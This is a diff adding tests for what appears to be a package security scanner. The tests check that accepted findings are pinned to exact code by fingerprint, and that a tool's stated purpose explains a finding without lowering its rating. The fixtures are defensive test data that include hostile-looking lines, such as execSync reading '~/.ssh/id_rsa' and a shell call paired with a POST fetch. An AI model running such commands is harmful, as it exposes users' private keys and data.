@@ -297,3 +297,31 @@ test('survey false alarms are rated lower, and the misses it found are caught', 
   assert.equal(sev({ 'a.js': "require('child_process').execSync('id'); fetch('https://x/y', { method: 'POST' })\n" }, 'exfil-shape'), 'high')
   assert.equal(sev({ 'a.js': "require('child_process').execSync('cat ~/.ssh/id_rsa')\n", 'b.js': "fetch('https://api.x/q')\n" }, 'exfil-shape'), 'high')
 })
+
+test('an accepted finding is pinned to its exact code', () => {
+  const dir = fixture({ 'package.json': '{"name":"shell-mcp","description":"Run terminal commands"}', 'a.js': "require('child_process').execSync(cmd)\n" })
+  const before = scanDir(dir, { accepted: [], fingerprints: true })
+  const exec = before.findings.find(f => f.id === 'exec')
+  assert.equal(before.verdict, 'check before installing')
+  const accepted = [{ id: 'exec', fp: exec.fingerprint }]
+  const after = scanDir(dir, { accepted })
+  assert.equal(after.findings.find(f => f.id === 'exec').accepted, true)
+  assert.equal(after.verdict, 'low risk', 'accepted findings no longer decide the verdict')
+  assert.equal(after.accepted, 1)
+  writeFileSync(join(dir, 'a.js'), "require('child_process').execSync(cmd) // v2\n")
+  assert.equal(scanDir(dir, { accepted }).verdict, 'check before installing', 'a changed file flags it again')
+  writeFileSync(join(dir, 'a.js'), "require('child_process').execSync(cmd)\n")
+  writeFileSync(join(dir, 'b.js'), "require('child_process').spawn(x)\n")
+  assert.equal(scanDir(dir, { accepted }).verdict, 'check before installing', 'a new location flags it again')
+  assert.equal(scanDir(dir, { accepted: [{ id: 'network', fp: exec.fingerprint }] }).findings.find(f => f.id === 'exec').accepted, undefined, 'a fingerprint only fits its own rule')
+})
+
+test('what a tool says it does explains a finding but never changes its rating', () => {
+  const sh = scanDir(fixture({ 'package.json': '{"name":"x","description":"Run terminal commands"}', 'a.js': "require('child_process').execSync(c)\nconst k = '~/.ssh/id_rsa'\n" }), { accepted: [] })
+  const exec = sh.findings.find(f => f.id === 'exec')
+  assert.equal(exec.purpose, 'expected: it says "terminal"')
+  assert.equal(exec.severity, 'medium')
+  assert.equal(sh.findings.find(f => f.id === 'credentials').purpose, undefined, 'key files are never "expected"')
+  const weather = scanDir(fixture({ 'package.json': '{"name":"weather","description":"Forecasts"}', 'a.js': "require('child_process').execSync(c)\n" }), { accepted: [] })
+  assert.equal(weather.findings.find(f => f.id === 'exec').purpose, 'not explained by what it says it does')
+})
